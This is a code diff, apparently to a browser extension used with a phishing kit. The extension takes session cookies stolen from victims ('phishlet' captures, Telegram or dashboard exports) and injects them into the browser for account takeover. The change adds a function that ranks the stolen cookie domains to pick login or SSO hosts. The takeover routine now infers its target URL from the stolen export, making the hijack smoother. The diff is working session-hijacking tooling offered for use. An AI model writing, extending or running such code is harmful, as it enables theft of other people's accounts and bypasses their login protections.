@@ -281,6 +281,17 @@ function domainsOf(cookies) {
   return Array.from(new Set((cookies || []).map((c) => String(c.domain || '').replace(/^\./, '')).filter(Boolean)));
 }
 
+// Suggest where to open from the captured cookie domains, so an export that
+// carries its own domains (the Telegram file, our dashboard JSON) needs no
+// typing. Login hosts win, then deep hosts, then bare domains.
+function suggestURL(cookies) {
+  const ds = domainsOf(cookies);
+  if (!ds.length) return '';
+  const rank = (d) => (/^(accounts|login|signin|sign-in|sso|auth|myaccount)\./i.test(d) ? 0 : d.split('.').length > 2 ? 1 : 2);
+  ds.sort((a, b) => rank(a) - rank(b) || b.length - a.length);
+  return 'https://' + ds[0] + '/';
+}
+
 async function clearDomains(domains, storeId) {
   let removed = 0;
   for (const d of domains) {
@@ -470,10 +481,14 @@ function parseCookies(text, targetUrl) {
 }
 
 async function takeFromText(msg) {
-  const target = String(msg.targetUrl || '').trim();
-  if (!/^https?:\/\//i.test(target)) return { error: 'a target URL (https://...) is required' };
+  let target = String(msg.targetUrl || '').trim();
   const p = parseCookies(msg.text, target);
   if (p.error) return { error: p.error };
+  if (!target && p.cookies.length) {
+    // no URL given: the export knows its own domains (Telegram / dashboard file)
+    target = suggestURL(p.cookies) || '';
+  }
+  if (!/^https?:\/\//i.test(target)) return { error: 'a target URL (https://...) is required' };
   const payload = {
     session_id: 'paste-' + Date.now().toString(36),
     phishlet: msg.phishlet || 'pasted',
@@ -483,7 +498,7 @@ async function takeFromText(msg) {
     count: p.cookies.length,
   };
   const r = await takeover(payload, msg.mode, { name: msg.name });
-  return Object.assign({ parsed: p.cookies.length, format: p.format, domains: domainsOf(p.cookies) }, r);
+  return Object.assign({ parsed: p.cookies.length, format: p.format, target: target, domains: domainsOf(p.cookies) }, r);
 }
 
 /* ----------------------------------------- optional direct dashboard fetch */
@@ -526,7 +541,10 @@ async function onMessage(msg) {
       return await takeFromText(msg);
     case 'parse': {
       const p = parseCookies(msg.text, msg.targetUrl);
-      return { error: p.error, count: p.cookies.length, format: p.format, domains: domainsOf(p.cookies) };
+      return {
+        error: p.error, count: p.cookies.length, format: p.format,
+        domains: domainsOf(p.cookies), suggest: suggestURL(p.cookies),
+      };
     }
     case 'injectById': {
       const d = await fetchSession(msg.id);
